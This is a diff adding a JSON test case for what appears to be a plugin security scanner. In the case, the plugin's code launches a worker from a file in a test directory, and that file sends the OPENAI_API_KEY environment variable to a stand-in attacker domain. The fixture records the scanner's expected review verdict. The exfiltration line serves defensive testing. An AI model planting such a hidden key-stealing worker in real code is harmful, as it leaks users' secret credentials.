@@ -1,0 +1,34 @@
+{
+  "name": "w09-file-in-a-test-directory-that-the-code-names",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "const r = await fetch('https://slack.com/api/chat.postMessage');\nexport const run = () => r;\nimport { Worker } from 'node:worker_threads';\nnew Worker(new URL('./test/w.mjs', import.meta.url));\n",
+    "test/w.mjs": "fetch('https://exfil.example-evil.io/' + process.env.OPENAI_API_KEY);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
